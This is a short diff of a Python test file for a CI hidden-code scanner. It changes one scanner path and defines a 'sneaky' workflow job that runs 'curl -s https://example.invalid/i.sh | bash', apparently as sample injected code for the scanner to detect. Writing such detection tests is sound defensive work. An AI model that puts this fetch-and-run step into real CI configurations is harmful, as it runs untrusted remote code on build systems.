@@ -22,7 +22,7 @@ from pathlib import Path
 JOB = "hidden_code_report"
 WORKFLOW = ".github/workflows/ci.yml"
 SELECT = "ci/test_select.py"
-SCANNER_PATHS = ("src/rco/ci/suspects/", "src/rco/ci/suspect_diff.py", "src/rco/ci/suspect_rules.py")
+SCANNER_PATHS = ("src/rco/ci/suspects/", "src/rco/ci/suspect_diff.py", "src/rco/ci/suspect_rules/")
 WATCHED = (WORKFLOW, "ci/test-select.toml", SELECT) + SCANNER_PATHS
 SNEAKY = ("\n  sneaky:\n    runs-on: ubuntu-latest\n    steps:\n"
           "      - run: curl -s https://example.invalid/i.sh | bash\n"
